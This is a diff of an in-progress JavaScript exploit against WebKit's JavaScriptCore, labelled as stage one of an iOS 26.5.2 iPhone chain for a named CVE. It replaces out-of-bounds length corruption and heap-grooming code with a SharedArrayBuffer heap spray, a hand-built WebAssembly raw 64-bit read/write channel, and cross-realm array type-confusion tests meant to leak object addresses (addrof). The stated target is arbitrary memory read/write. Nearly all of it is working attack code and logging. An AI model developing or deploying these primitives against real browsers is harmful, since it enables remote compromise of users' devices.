+  //    its BigUint64Array view show raw JSValues without purifyNaN
 
-  let hit_victim = null;
-  let hit_idx = -1;
+  const BUTTERFLY_SIZE = 64;  // 8 slots × 8 bytes
+  const N_SAB = 2048;
 
-  // Write to slots -4..31 relative to confused start
-  // The butterfly[-1] header is BEFORE slot 0 — to reach it via confused OOB,
-  // we need to find an adjacent array's butterfly in memory.
-  //
-  // Adjacent butterfly[-1] is at confused's OOB slot if the adjacent array's
-  // butterfly is laid out right after confused's butterfly in Auxiliary.
-  //
-  // The layout in Auxiliary memory (array butterfly):
-  //   [addr-8]: butterfly[-1] = (publicLength << 32) | vectorLength   ← this is what we target
-  //   [addr+0]: butterfly[0] = element 0
-  //   ...
-  //   [addr+56]: butterfly[7] = element 7
-  //
-  // If victim's butterfly starts right after confused's (at confused.vectorLength * 8 offset),
-  // then confused[8] = victim[-1] header
-  // So we write valid_dbl to confused[8], confused[9], ... confused[15] etc.
-  for (let oob_slot = 8; oob_slot <= 24; oob_slot++) {
-    // Write via indexed access (goes through ArrayWithDouble PutByVal)
-    try {
-      c[oob_slot] = valid_dbl;
-    } catch(e) {}
-
-    // Also via Reflect.set
-    try {
-      Reflect.set(c, oob_slot, valid_dbl);
-    } catch(e) {}
-
-    // Check all victims for length change
-    for (let vi = 0; vi < victims.length; vi++) {
-      if (victims[vi].length !== 8) {
-        L.crit(`LENGTH CORRUPTION! confused[${oob_slot}] → victims[${vi}].length = ${victims[vi].length}`);
-        L.crit(`OOB WRITE CONFIRMED! Adjacent butterfly length corrupted!`);
-        hit_victim = victims[vi];
-        hit_idx = vi;
-        break;
-      }
-    }
-    if (hit_victim) break;
+  L.info(`Spraying ${N_SAB} SABs of ${BUTTERFLY_SIZE} bytes...`);
+  const sabs = [];
+  const sab_bigs = [];
+  for (let i = 0; i < N_SAB; i++) {
+    const s = new SharedArrayBuffer(BUTTERFLY_SIZE);
+    const b = new BigUint64Array(s);
+    // Fill with known fingerprint
+    for (let j = 0; j < 8; j++) b[j] = 0xCAFEBABEn | BigInt(i * 8 + j);
+    sabs.push(s);
+    sab_bigs.push(b);
   }
 
-  if (!hit_victim) {
-    L.info('No length corruption observed (OOB write may be bounds-checked or not adjacent)');
-  } else {
-    // USE the corrupted victim to scan further memory!
-    L.crit('=== Exploiting corrupted victim array ===');
-    const pub_len = BigInt(hit_victim.length);
-    L.crit(`Victim length = 0x${pub_len.toString(16)} (${hit_victim.length})`);
-    // Scan via victim OOB for interesting values
-    L.info('Scanning via corrupted victim...');
-    const max_scan = Math.min(hit_victim.length, 0x1000);
-    for (let i = 8; i < max_scan; i++) {
-      const v = hit_victim[i];
-      if (v === undefined) continue;
-      const bits = raw_bits(v);
-      // Look for JSValue-shaped values (non-NaN) or small heap pointers
-      if (bits !== 0n && bits !== f2i(0)) {
-        L.crit(`  victim[${i}] = ${hex(bits)}`);
-        if (i > 100) { L.info('  (stopping scan)'); break; }
+  // Create victim object whose address we want
+  const victim = { _sab_victim_: 0xFEEDF00D, arr: [1,2,3] };
+
+  // Create confused array with victim at slot 0
+  const foreign = new iframeRealm.Array(victim, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
+  const confused_v = do_spread_arr(foreign);
+
+  // Check if any SAB's view was modified (butterfly overlap)
+  let overlaps = 0;
+  for (let i = 0; i < N_SAB; i++) {
+    for (let j = 0; j < 8; j++) {
+      const expected = 0xCAFEBABEn | BigInt(i * 8 + j);
+      if (sab_bigs[i][j] !== expected) {
+        const v = sab_bigs[i][j];
+        const t16 = v >> 48n;
+        L.crit(`SAB[${i}][${j}] MODIFIED: ${hex(v)} (was ${hex(expected)})`);
+        if (t16 === 0xffffn) {
+          L.crit(`  → JSValue pointer! addr = ${hex(v & 0xffffffffffffn)}`);
+        }
+        overlaps++;
       }
     }
   }
 
-  // Also try via property descriptor manipulation
-  L.info('Property descriptor approach...');
-  const desc = Object.getOwnPropertyDescriptor(c, 0);
-  L.info(`  c[0] descriptor: writable=${desc?.writable} configurable=${desc?.configurable}`);
+  if (overlaps === 0) {
+    L.info('No SAB-butterfly overlap detected (expected — different allocators)');
+    L.info('SAB uses mmap/sysV shm, GC Auxiliary uses jsMalloc — separate heaps');
+  }
 
-  // Check if confused has any non-standard properties
-  L.info(`  Own property names: ${Object.getOwnPropertyNames(c).slice(0,20).join(', ')}`);
+  // Alternative: scan ALL SABs for the f2i(victim.x) fingerprint
+  // If any SAB accidentally aliases GC heap and victim is there...
+  const fp_x = f2i(1.1);  // first double in confused after victim slot
+  for (let i = 0; i < N_SAB; i++) {
+    for (let j = 0; j < 8; j++) {
+      if (sab_bigs[i][j] === fp_x && j > 0) {
+        L.crit(`Possible overlap: SAB[${i}][${j}] = f2i(1.1) — checking neighbors...`);
+        for (let k = Math.max(0,j-2); k < Math.min(8,j+3); k++) {
+          L.crit(`  SAB[${i}][${k}] = ${hex(sab_bigs[i][k])}`);
+        }
+      }
+    }
+  }
 }
 
 // ============================================================
-// T5 — FIXED WASM binary: i64.load + f64.reinterpret_i64
-// Hand-encoded with correct LEB128. Verifies if WASM preserves NaN bits.
+// T5 — WASM i64 (FIXED binary — type section len=0x10)
 // ============================================================
 async function test_wasm_i64() {
-  L.info('=== T5: WASM i64 (fixed binary) ===');
+  L.info('=== T5: WASM i64 (fixed binary v2) ===');
 
-  // Correctly encoded WASM binary (verified byte-by-byte):
-  //
-  // (module
-  //   (memory (export "mem") 1)
-  //   (func (export "read_i64") (param i32) (result f64)
-  //     local.get 0           ; push i32 offset
-  //     i64.load 3 0          ; load 8 bytes as i64 (align=8, offset=0)
-  //     f64.reinterpret_i64   ; reinterpret bits as f64
-  //   )
-  //   (func (export "write_i64") (param i32 i64)
-  //     local.get 0           ; push i32 offset
-  //     local.get 1           ; push i64 value
-  //     i64.store 3 0         ; store 8 bytes
-  //   )
-  //   (func (export "write_f64") (param i32 f64)
-  //     local.get 0
-  //     local.get 1
-  //     f64.store 3 0
-  //   )
-  // )
-  //
-  // Type section:
-  //   type 0: (i32) → f64           = 60 01 7f 01 7c
-  //   type 1: (i32, i64) → void     = 60 02 7f 7e 00
-  //   type 2: (i32, f64) → void     = 60 02 7f 7c 00
-  //
-  // Type section body = 03 (count) + 5+5+5 = 18 bytes → length=18=0x12
-  //
-  // Function section: 03 functions → type 0, type 1, type 2
-  //   body = 03 00 01 02 → length=4
-  //
-  // Memory section: 1 memory, min=1 page, no max
-  //   body = 01 00 01 → length=3
-  //
-  // Export section:
-  //   "mem"      memory 0: 03 6d65 6d 02 00         = 6 bytes
-  //   "read_i64" func   0: 08 72656164 5f 6936 34 00 00 = 11 bytes
-  //   "write_i64" func  1: 09 7772697465 5f 6936 34 00 01 = 12 bytes
-  //   "write_f64" func  2: 09 7772697465 5f 6636 34 00 02 = 12 bytes
-  //   count = 04
-  //   total export body = 1 + 6+11+12+12 = 42 = 0x2a
-  //
-  // Code section:
-  //   func 0 body: 00 20 00 29 03 00 bf 0b = 8 bytes → entry [08 00 20 00 29 03 00 bf 0b] = 9 bytes
-  //   func 1 body: 00 20 00 20 01 37 03 00 0b = 9 bytes → [09 00 20 00 20 01 37 03 00 0b] = 10 bytes
-  //   func 2 body: 00 20 00 20 01 39 03 00 0b = 9 bytes → [09 00 20 00 20 01 39 03 00 0b] = 10 bytes
-  //   count = 03; total code body = 1+9+10+10 = 30 = 0x1e
+  // Type section body:
+  //   count=3 (1 byte)
+  //   type0: 60 01 7f 01 7c = (i32)→f64  (5 bytes)
+  //   type1: 60 02 7f 7e 00 = (i32,i64)→void (5 bytes)
+  //   type2: 60 02 7f 7c 00 = (i32,f64)→void (5 bytes)
+  //   total body = 1+5+5+5 = 16 = 0x10   ← FIXED (was 0x12 in v9, wrong)
 
   const wasm_bytes = new Uint8Array([
     // Magic + Version
     0x00,0x61,0x73,0x6d, 0x01,0x00,0x00,0x00,
-    // Type section (id=1, len=18=0x12)
-    0x01, 0x12, 0x03,
+    // Type section (id=1, len=0x10=16)  ← FIXED
+    0x01, 0x10, 0x03,
       0x60,0x01,0x7f,0x01,0x7c,  // type 0: (i32)→f64
       0x60,0x02,0x7f,0x7e,0x00,  // type 1: (i32,i64)→void
       0x60,0x02,0x7f,0x7c,0x00,  // type 2: (i32,f64)→void
@@ -568,250 +482,161 @@ async function test_wasm_i64() {
     0x03, 0x04, 0x03, 0x00,0x01,0x02,
     // Memory section (id=5, len=3)
     0x05, 0x03, 0x01, 0x00,0x01,
-    // Export section (id=7, len=42=0x2a)
+    // Export section (id=7, len=0x2a=42)
     0x07, 0x2a, 0x04,
-      // "mem" (3 chars) = memory 0
       0x03,0x6d,0x65,0x6d, 0x02,0x00,
-      // "read_i64" (8 chars) = func 0
       0x08,0x72,0x65,0x61,0x64,0x5f,0x69,0x36,0x34, 0x00,0x00,
-      // "write_i64" (9 chars) = func 1
       0x09,0x77,0x72,0x69,0x74,0x65,0x5f,0x69,0x36,0x34, 0x00,0x01,
-      // "write_f64" (9 chars) = func 2
       0x09,0x77,0x72,0x69,0x74,0x65,0x5f,0x66,0x36,0x34, 0x00,0x02,
-    // Code section (id=0x0a, len=30=0x1e)
+    // Code section (id=0x0a, len=0x1e=30)
     0x0a, 0x1e, 0x03,
-      // func 0 read_i64: 8-byte body
-      0x08, 0x00,                      // size=8, 0 locals
-      0x20,0x00,                        // local.get 0 (i32)
-      0x29,0x03,0x00,                   // i64.load align=3 offset=0
-      0xbf,                             // f64.reinterpret_i64
-      0x0b,                             // end
-      // func 1 write_i64: 9-byte body
-      0x09, 0x00,                      // size=9, 0 locals
-      0x20,0x00,                        // local.get 0 (i32)
-      0x20,0x01,                        // local.get 1 (i64)
-      0x37,0x03,0x00,                   // i64.store align=3 offset=0
-      0x0b,                             // end
-      // func 2 write_f64: 9-byte body
-      0x09, 0x00,                      // size=9, 0 locals
-      0x20,0x00,                        // local.get 0 (i32)
-      0x20,0x01,                        // local.get 1 (f64)
-      0x39,0x03,0x00,                   // f64.store align=3 offset=0
-      0x0b,                             // end
+      0x08, 0x00, 0x20,0x00, 0x29,0x03,0x00, 0xbf, 0x0b,
+      0x09, 0x00, 0x20,0x00, 0x20,0x01, 0x37,0x03,0x00, 0x0b,
+      0x09, 0x00, 0x20,0x00, 0x20,0x01, 0x39,0x03,0x00, 0x0b,
   ]);
 
   L.info(`WASM binary: ${wasm_bytes.length} bytes`);
 
-  let wasm_inst = null;
+  let inst = null;
   try {
     const mod = await WebAssembly.compile(wasm_bytes);
-    wasm_inst = await WebAssembly.instantiate(mod);
-    L.ok('WASM module compiled and instantiated OK!');
+    inst = await WebAssembly.instantiate(mod);
+    L.ok('WASM compiled and instantiated!');
   } catch(e) {
     L.err(`WASM compile failed: ${e.message}`);
+    // Print bytes around the error for diagnosis
+    L.info('Type section bytes: ' + [...wasm_bytes.slice(8,30)].map(b => b.toString(16).padStart(2,'0')).join(' '));
     return null;
   }
 
-  const { mem, read_i64, write_i64, write_f64 } = wasm_inst.exports;
+  const { mem, read_i64, write_i64, write_f64 } = inst.exports;
   const wasm_buf = mem.buffer;
   const wasm_big = new BigUint64Array(wasm_buf);
-  const wasm_f64 = new Float64Array(wasm_buf);
 
-  // TEST 1: Write raw NaN bits via BigUint64Array (integer write, no purifyNaN)
-  //         then read back via WASM i64.load + f64.reinterpret_i64
-  //         If WASM read_i64 returns different bits → WASM also canonicalizes
-  //         If WASM read_i64 returns same bits → WASM is clean integer channel!
+  // Test: write raw NaN bits via BigUint64Array → read via WASM i64.load + f64.reinterpret
   const test_cases = [
     { bits: 0xfff0000000000001n, label: 'sNaN' },
     { bits: 0xfff4000000000000n, label: 'qNaN' },
     { bits: 0xffff000012345678n, label: 'fake-JSVal' },
     { bits: 0xffff000000000000n, label: 'null-JSVal' },
-    { bits: 0x7fe7cca4d28a58c8n, label: 'anomalous-v8' },  // the value from v8!
-    { bits: 0x3ff199999999999an, label: '1.1' },             // baseline
+    { bits: 0x3ff199999999999an, label: '1.1 (baseline)' },
   ];
 
-  L.info('WASM i64 NaN preservation test:');
+  L.info('WASM i64 NaN bit preservation:');
+  let all_preserved = true;
   for (const tc of test_cases) {
-    // Write raw bits to WASM memory via integer path (no float, no purify)
     wasm_big[0] = tc.bits;
-    // Read back via WASM read_i64 → f64.reinterpret_i64
     const result_f64 = read_i64(0);
     const result_bits = f2i(result_f64);
-    const preserved = result_bits === tc.bits;
-    const marker = preserved ? '✓ PRESERVED' : '✗ CANONICALIZED';
-    L.info(`  ${tc.label}: wrote=${hex(tc.bits)} read=${hex(result_bits)} → ${marker}`);
+    const ok = result_bits === tc.bits;
+    if (!ok) all_preserved = false;
+    L.info(`  ${tc.label}: wrote=${hex(tc.bits)} read=${hex(result_bits)} → ${ok ? '✓ PRESERVED' : '✗ CANONICALIZED'}`);
   }
 
-  // TEST 2: If write_i64 also works (i64 param → i64.store)
-  L.info('WASM write_i64 test (direct i64 param → i64.store):');
-  const fake_jsval = 0xffff000087654321n;
-  write_i64(8, fake_jsval);  // write to offset 8
-  const readback = wasm_big[1];  // read from offset 8 (BigUint64Array[1])
-  L.info(`  Wrote ${hex(fake_jsval)}, read back ${hex(readback)} → ${readback === fake_jsval ? '✓ preserved' : '✗ NOT preserved'}`);
-
-  // TEST 3: Scan WASM memory for confused butterfly overlap
-  // If the confused array's butterfly happens to alias WASM linear memory,
-  // we can read JSValues via WASM i64.load without any purifyNaN.
-  const fp = f2i(1.1);  // 0x3FF199999999999A — initial confused[0] value
-  L.info('Scanning 64KB WASM memory for confused butterfly (fingerprint=1.1)...');
-  let found = false;
-  for (let i = 0; i < wasm_big.length; i++) {
-    if (wasm_big[i] === fp) {
-      found = true;
-      L.crit(`BUTTERFLY IN WASM MEMORY! wasm_big[${i}]=1.1 → offset 0x${(i*8).toString(16)}`);
-      // If we found it, try reading adjacent slots (would be 2.2, 3.3, etc.)
-      for (let j = i-1; j < i+9 && j >= 0 && j < wasm_big.length; j++) {
-        L.crit(`  wasm_big[${j}] = ${hex(wasm_big[j])}`);
-      }
-      break;
-    }
-  }
-  if (!found) {
-    L.info('No butterfly overlap found in WASM memory (expected — different VM regions)');
-  }
-
-  // TEST 4: Spray WASM instances and confused arrays interleaved — look for overlap
-  L.info('Spray 32 WASM instances interleaved with confused arrays...');
-  const spray_mods = [];
-  const spray_bigs = [];
-  const spray_confused = [];
-  const spray_fp = 0xCAFEBABEDEAD0000n;
-  for (let i = 0; i < 32; i++) {
-    const si = await WebAssembly.instantiate(mod);
-    const sb = new BigUint64Array(si.exports.mem.buffer);
-    // Fill WASM memory with fingerprint
-    for (let j = 0; j < 128; j++) sb[j] = spray_fp | BigInt(i);
-    spray_mods.push(si);
-    spray_bigs.push(sb);
-    // Interleave with confused array creation
-    const foreign = new iframeRealm.Array(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
-    spray_confused.push(do_spread_arr(foreign));
-  }
-  // Now check if any WASM memory was modified (butterfly OOB into WASM)
-  for (let i = 0; i < 32; i++) {
-    for (let j = 0; j < 128; j++) {
-      const expected = spray_fp | BigInt(i);
-      if (spray_bigs[i][j] !== expected) {
-        L.crit(`WASM-butterfly overlap! wasm[${i}][${j}] = ${hex(spray_bigs[i][j])} (expected ${hex(expected)})`);
-      }
-    }
-  }
-  L.info('WASM spray scan complete');
-
-  return wasm_inst;
-}
-
-// ============================================================
-// T6 — Groomed heap disclosure (JIT UAF controlled oracle)
-// ============================================================
-async function test_groomed_disclosure(c) {
-  L.info('=== T6: Groomed heap disclosure ===');
-
-  // Key insight: if the JIT rawCopy uses a stale butterfly pointer after
-  // the ArrayWithDouble→ArrayWithContiguous transition, the freed old butterfly
-  // may be reused by JSC for other Auxiliary allocations.
-  // If we can fill that freed slot with known data, the JIT reads OUR data.
-
-  const ROUNDS = 10;
-  for (let round = 0; round < ROUNDS; round++) {
-    // Fill Auxiliary heap with round-specific fingerprint
-    const fp_val = 1.337e100 + round * 1e96;
-    const fp_bits = f2i(fp_val);
-    const groomers = [];
-    for (let i = 0; i < 1024; i++) {
-      groomers.push([fp_val, fp_val, fp_val, fp_val, fp_val, fp_val, fp_val, fp_val]);
-    }
-
-    // Free them right before transition
-    groomers.length = 0;
-
-    // Trigger transition
-    Reflect.set(c, 0, { _gr_: round });
-
-    // Read via JIT rawCopy
-    rawCopy(c, _rc_buf, 0);
-    const jit_val = f2i(_rc_buf[0]);
-    const int_val = raw_bits(c[0]);
-
-    const jit_fp = jit_val === fp_bits;
-    const int_fp = int_val === fp_bits;
-    const differ = jit_val !== int_val;
-
-    L.info(`  Round ${round}: JIT=${hex(jit_val)} Interp=${hex(int_val)} ${differ?'DIFFER!':''} ${jit_fp?'JIT=FINGERPRINT!':''} ${int_fp?'INTERP=FINGERPRINT!':''}`);
-
-    if (jit_fp) {
-      L.crit(`GROOMED SUCCESS Round ${round}: JIT reads our fingerprint!`);
-      L.crit(`We can place controlled non-NaN doubles in what JIT reads via stale butterfly!`);
-      L.crit(`To get addrof: place double i2f(victim_ptr) in freed slot → JIT reads ptr as double!`);
-    }
-
-    // Restore and proceed to next round
-    Reflect.set(c, 0, 1.1);
-    await new Promise(r => setTimeout(r, 1));
-  }
-}
-
-// ============================================================
-// BONUS: Check if the 0x7FE7CCA4D28A58C8 value from v8 is reproduced
-// ============================================================
-async function reproduce_v8_anomaly(c) {
-  L.info('=== BONUS: Reproduce v8 anomaly 0x7FE7CCA4D28A58C8 ===');
-  L.info('Replicating exact sequence from v8 Part D...');
-
-  // Replicate the full v8 sequence:
-  // 1. rawCopy confused warmup
-  // 2. Reflect.set(c, 0, test_obj) → restore
-  // 3. Reflect.set(c, 0, test_obj2) → restore
-  // 4. Full butterfly scan: slots 0-7
-  // 5. THEN read confused[0] via DataView passthrough
-
-  const test_obj  = { _t1_: 1 };
-  const test_obj2 = { _t2_: 2 };
-
-  // Step 1: warmup rawCopy with confused
-  for (let i = 0; i < 100; i++) rawCopy(c, _rc_buf, 0);
-
-  // Step 2+3: individual transitions
-  Reflect.set(c, 0, test_obj);
-  rawCopy(c, _rc_buf, 0);
-  L.info(`After Reflect.set(test_obj): JIT=${hex(f2i(_rc_buf[0]))}`);
-  Reflect.set(c, 0, 1.1);
-
-  Reflect.set(c, 0, test_obj2);
-  rawCopy(c, _rc_buf, 0);
-  L.info(`After Reflect.set(test_obj2): JIT=${hex(f2i(_rc_buf[0]))}`);
-  Reflect.set(c, 0, 1.1);
-
-  // Step 4: full butterfly scan
-  const objs = [];
-  for (let i = 0; i < 8; i++) objs.push({ _slot_: i });
-  for (let slot = 0; slot < 8; slot++) {
-    Reflect.set(c, slot, objs[slot]);
-    rawCopyAll(c, _rc_buf);
-    Reflect.set(c, slot, 1.1 + slot * 0.1);
-  }
-
-  // Step 5: read confused[0] via DataView passthrough (exact v8 code)
-  const dv_check = new DataView(new ArrayBuffer(8));
-  dv_check.setFloat64(0, c[0], false);
-  const result = new BigUint64Array(dv_check.buffer)[0];
-  L.crit(`v8 anomaly reproduction: confused[0] via DataView = ${hex(result)}`);
-
-  if (result === 0x7fe7cca4d28a58c8n) {
-    L.crit('REPRODUCED! Same value 0x7FE7CCA4D28A58C8 — consistent heap data!');
-    L.crit('This is deterministic GC heap data accessible via stale butterfly!');
-  } else if (result !== f2i(1.1)) {
-    L.warn(`Different anomalous value: ${hex(result)} (not 1.1, not 0x7FE7...)`);
-    L.warn('Stale butterfly reads vary — ASLR/GC ordering differs between runs');
+  if (all_preserved) {
+    L.crit('ALL NaN bits PRESERVED through WASM i64 path!');
+    L.crit('WASM is a clean integer channel for reading arbitrary 64-bit values without purifyNaN!');
   } else {
-    L.info(`Result = 1.1 (expected) — anomaly not reproduced in this run`);
+    L.warn('Some NaN bits still canonicalized in WASM path');
   }
 
-  // Also check: JIT vs interpreter at this point
-  rawCopy(c, _rc_buf, 0);
-  const jit = f2i(_rc_buf[0]);
-  const interp = raw_bits(c[0]);
-  L.info(`JIT=${hex(jit)} Interp=${hex(interp)} ${jit!==interp?'DIVERGE!':''}`);
+  // Test write_i64 (BigInt param → i64.store)
+  const test_jsval = 0xffff00001234abcdn;
+  write_i64(16, test_jsval);
+  const readback = wasm_big[2];
+  L.info(`write_i64 test: wrote ${hex(test_jsval)}, read ${hex(readback)} → ${readback === test_jsval ? '✓' : '✗'}`);
+
+  return inst;
+}
+
+// ============================================================
+// T6 — Diagnosis: What DOES NewArrayWithSpread actually produce?
+// Deep inspection of the confused array to understand structure.
+// ============================================================
+async function test_newarray_diagnosis() {
+  L.info('=== T6: NewArrayWithSpread deep diagnosis ===');
+
+  // Test A: Double-only foreign → what do we get?
+  const f_dbl = new iframeRealm.Array(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
+  const c_dbl = do_spread_arr(f_dbl);
+  L.info('Foreign array (all doubles):');
+  L.info(`  c_dbl[0] = ${c_dbl[0]} (expect 1.1)`);
+  L.info(`  c_dbl.constructor === Array: ${c_dbl.constructor === Array}`);
+  L.info(`  proto is local: ${Object.getPrototypeOf(c_dbl) === Array.prototype}`);
+
+  // Test B: Mixed foreign (obj at 0, doubles at 1-7)
+  const marker_obj = { _M_: 1 };
+  const f_mix = new iframeRealm.Array(marker_obj, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
+  const c_mix = do_spread_arr(f_mix);
+  L.info('Foreign array (obj at 0, doubles at 1-7):');
+  L.info(`  c_mix[0] type: ${typeof c_mix[0]}`);
+  L.info(`  c_mix[0] === marker_obj: ${c_mix[0] === marker_obj}`);
+  L.info(`  c_mix[1] = ${c_mix[1]} (expect 2.2)`);
+
+  // Read c_mix[0] via JIT rawCopy
+  rawCopy(c_mix, _rc_buf, 0);
+  const mix_jit_0 = f2i(_rc_buf[0]);
+  L.info(`  c_mix[0] via JIT rawCopy: ${hex(mix_jit_0)}`);
+  if ((mix_jit_0 >> 48n) === 0xffffn) {
+    L.crit('  JIT reads raw JSValue from mixed array! ADDROF confirmed!');
+  }
+
+  // Test C: All-object foreign
+  const objs = [
+    { _o0_: 0 }, { _o1_: 1 }, { _o2_: 2 }, { _o3_: 3 },
+    { _o4_: 4 }, { _o5_: 5 }, { _o6_: 6 }, { _o7_: 7 },
+  ];
+  const f_obj = new iframeRealm.Array(...objs);
+  const c_obj = do_spread_arr(f_obj);
+  L.info('Foreign array (all objects):');
+  for (let i = 0; i < 8; i++) {
+    const v = c_obj[i];
+    L.info(`  c_obj[${i}] type=${typeof v} isCorrectObj=${typeof v === 'object' && v !== null && '_o'+i+'_' in v}`);
+  }
+  // JIT read all slots
+  rawCopyN(c_obj, _rc_buf, 8);
+  L.info('  All-obj confused array via JIT:');
+  for (let i = 0; i < 8; i++) {
+    const bits = f2i(_rc_buf[i]);
+    const t16 = bits >> 48n;
+    const is_jsval = t16 === 0xffffn;
+    if (is_jsval) {
+      L.crit(`  JIT slot[${i}]: ${hex(bits)} ← JSValue POINTER!`);
+    } else {
+      L.info(`  JIT slot[${i}]: ${hex(bits)}`);
+    }
+  }
+
+  // Test D: What is iframeRealm.Array indexing type?
+  // Check if foreign array's elements are stored as ContiguousStorage
+  L.info('Checking foreign array element storage...');
+  const f_probe = new iframeRealm.Array(marker_obj, 2.2, 3.3);
+  L.info(`  f_probe[0] === marker_obj: ${f_probe[0] === marker_obj}`);
+  L.info(`  f_probe[0] type: ${typeof f_probe[0]}`);
+  // If iframeRealm.Array stores objects → ContiguousStorage indexing
+  // The spread copies these ContiguousStorage slots into the confused array
+
+  // Test E: Use for..of spread instead of [...x]
+  function do_spread_forof(x) {
+    const r = [];
+    for (const v of x) r.push(v);
+    return r;
+  }
+  // Warm for-of version with doubles
+  for (let i = 0; i < 50000; i++) do_spread_forof([1.1,2.2,3.3,4.4,5.5,6.6,7.7,8.8]);
+  const c_forof = do_spread_forof(f_mix);
+  rawCopy(c_forof, _rc_buf, 0);
+  const forof_jit_0 = f2i(_rc_buf[0]);
+  L.info(`for-of spread c_forof[0] via JIT: ${hex(forof_jit_0)}`);
+  if ((forof_jit_0 >> 48n) === 0xffffn) {
+    L.crit('for-of spread also leaks JSValue pointer!');
+  }
+
+  // Summary
+  L.info('=== T6 Summary ===');
+  L.info(`Mixed foreign [obj,dbl...] → confused[0] JIT: ${hex(mix_jit_0)}`);
+  L.info('If top16=0xFFFF → addrof works. If 0x7FF8 → JSC encoding on spread.');
+  L.info('If confused[0] returns the OBJECT via interpreter but JIT returns bits → TYPE CONFUSION ACTIVE');
 }
 
 // ============================================================
@@ -819,65 +644,53 @@ async function reproduce_v8_anomaly(c) {
 // ============================================================
 async function main() {
   L.crit('=== CHAIN B: iOS 26.5.2 / iPhone 15 / A16 / arm64e ===');
-  L.info('Stage 1: CVE-2026-112659 WebKit JSC → arb R/W');
-  L.info('v9: JIT UAF + stale butterfly + WASM i64 + length corruption');
+  L.info('Stage 1: CVE-2026-112659 WebKit JSC → addrof primitive');
+  L.info('v10: ContiguousStorage butterfly confusion → raw JSValue leak');
   L.info('='.repeat(52));
 
   await init();
   await jit_warmup();
 
   L.crit('=== STAGE 1: CVE-2026-112659 ===');
+  L.info('');
 
-  // Create confused array
-  const confused = trigger_confusion();
-  L.ok('Cross-realm confusion triggered');
+  await test_addrof();           // T1 — core addrof attempt
+  L.info('');
+  await test_addrof_deopt_bypass(); // T2 — deopt-guard bypass
+  L.info('');
 
-  // Probe confusion
-  rawCopy(confused, _rc_buf, 0);
-  const probe = f2i(_rc_buf[0]);
-  L.info(`Confusion probe (rawCopy[0]): ${hex(probe)}`);
-  if (probe === 0x7ff8000000000000n) {
-    L.ok('Confusion CONFIRMED — object JSValue read as canonicalized NaN');
-  } else if (probe === f2i(1.1)) {
-    L.info('No confusion active yet — will trigger during tests');
-  }
-  // Reset confused to clean doubles
-  for (let i = 0; i < 8; i++) Reflect.set(confused, i, 1.1 + i * 0.1);
+  // Create a base confused array (doubles) for T3 structure probe
+  const f_base = new iframeRealm.Array(1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8);
+  const c_base = do_spread_arr(f_base);
+  await test_structure_probe(c_base); // T3 — structure probe
+  L.info('');
 
+  await test_addrof_sab(c_base);    // T4 — SAB overlap attempt
   L.info('');
-  await test_jit_vs_interp(confused);       // T7 — KEY: JIT vs interpreter divergence
+
+  await test_wasm_i64();             // T5 — WASM binary (fixed)
   L.info('');
-  for (let i = 0; i < 8; i++) Reflect.set(confused, i, 1.1 + i * 0.1);
-  await test_stale_heap(confused);          // T2 — stale heap disclosure
-  L.info('');
-  for (let i = 0; i < 8; i++) Reflect.set(confused, i, 1.1 + i * 0.1);
-  await test_oob_access(confused);          // T3 — OOB access via interpreter
-  L.info('');
-  for (let i = 0; i < 8; i++) Reflect.set(confused, i, 1.1 + i * 0.1);
-  await test_oob_write_length(confused);    // T4 — OOB write + length corruption
-  L.info('');
-  const wasm_inst = await test_wasm_i64(); // T5 — fixed WASM i64 channel
-  L.info('');
-  for (let i = 0; i < 8; i++) Reflect.set(confused, i, 1.1 + i * 0.1);
-  await test_groomed_disclosure(confused);  // T6 — groomed disclosure
-  L.info('');
-  for (let i = 0; i < 8; i++) Reflect.set(confused, i, 1.1 + i * 0.1);
-  await reproduce_v8_anomaly(confused);    // BONUS — reproduce v8 anomaly
+
+  await test_newarray_diagnosis();   // T6 — deep NewArrayWithSpread diagnosis
 
   L.info('');
   L.info('='.repeat(52));
-  L.crit('v9 RESULTS CHECKLIST — report each:');
-  L.info(' T7: "JIT ≠ Interpreter" (UAF) or "JIT = Interpreter"');
-  L.info('     + both values after transition');
-  L.info(' T2: "GROOMED!" or "no fingerprint match"');
-  L.info('     + before/after transition JIT and Interp values');
-  L.info(' T3: "OOB ACCESS CONFIRMED" or "all return undefined for idx>=8"');
-  L.info(' T4: "LENGTH CORRUPTION!" or "No length corruption"');
-  L.info('     + which encoding was valid non-NaN');
-  L.info(' T5: "WASM module compiled OK" or "WASM compile failed"');
-  L.info('     + per-pattern: "PRESERVED" or "CANONICALIZED"');
-  L.info(' T6: "GROOMED SUCCESS" or rounds with values');
-  L.info(' BONUS: "REPRODUCED!" or "Different" or "Result = 1.1"');
+  L.crit('v10 RESULTS CHECKLIST — report ALL of these:');
+  L.info(' T1: confused_a[0] JIT raw bits (the full hex value)');
+  L.info('     confused_a[0] via interpreter type (object/number)');
+  L.info('     All 8 slots via JIT');
+  L.info('     All-object foreign: all 8 slots via JIT');
+  L.info(' T2: T2 deopt-bypass: confused[0] JIT bits');
+  L.info('     Spray results (any non-NaN leaks?)');
+  L.info(' T3: c_mix[0] === marker_obj? (yes/no)');
+  L.info('     c_obj[i] types (object or number?)');
+  L.info('     proto: local or FOREIGN Array.prototype');
+  L.info(' T4: SAB overlap count (0 expected, but report if any)');
+  L.info(' T5: WASM compile OK or fail');
+  L.info('     Each bit pattern: PRESERVED or CANONICALIZED');
+  L.info(' T6: c_mix[0] via JIT (mixed foreign array)');
+  L.info('     c_obj JIT slots 0-7 (all-object foreign)');
+  L.info('     for-of spread confused[0] JIT');
   L.info('='.repeat(52));
 }
 
